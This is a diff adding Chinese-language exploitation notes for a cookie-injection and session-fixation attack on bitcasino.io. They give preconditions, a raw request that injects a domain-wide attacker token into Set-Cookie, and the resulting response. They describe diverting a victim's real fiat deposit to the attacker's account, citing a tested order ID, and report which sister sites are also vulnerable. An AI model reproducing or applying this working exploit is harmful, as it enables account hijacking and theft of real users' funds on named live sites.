@@ -1,0 +1,25 @@
+## 适用条件
+- 路由把请求参数直接拼进 Set-Cookie 头，未做 cookie 分隔符校验/编码。
+- 受害者已登录且 token cookie 为域级（Domain=.example.com）、非 HttpOnly。
+- 攻击者持有任意有效 token（开放注册即可）。
+
+## 原始请求/响应（bitcasino.io 实测）
+```
+GET /set-token/zh?token=<ATTACKER_JWT>;Domain=.bitcasino.io;Max-Age=31536000 HTTP/2.0
+Host: bitcasino.io
+Cookie: token=<VICTIM_JWT>; ...
+```
+```
+HTTP/2 302
+Location: https://bitcasino.io/zh
+Set-Cookie: token=<ATTACKER_JWT>;Domain=.bitcasino.io;Max-Age=31536000; Path=/
+```
+浏览器 jar 变为 [('.bitcasino.io', ATTACKER, expires≈1年后)]，GraphQL currentUser=攻击者账号，跨重载保持。
+
+## 放大到资金流
+受害者浏览器被固定后，其真实入金 SubmitFiatDeposit 携带 Bearer=攻击者，订单与 PSP 支付单（userId/transactionId）归属攻击者。实测订单 rawId=2yPJSQJCaSmizo5HL（100 CAD PAY88/INTERAC status=NEW），攻击者账本 1 条、受害者 0 条。
+
+## 坑
+- 不带 ;Domain= 只写 host-only，对已登录的域 cookie 受害者不生效（SSR 会删同名 host-only 副本）。
+- 同源码姊妹站需逐个验证：bitcasino9.io 同样成立；sportsbet.io 该路径不写 cookie（302 到首页带 token 参数）；livecasino.io 被 Cloudflare 挑战挡住。
+- 若目标设了 HttpOnly/无 Domain 的 cookie，需先找域级 cookie 写入面。
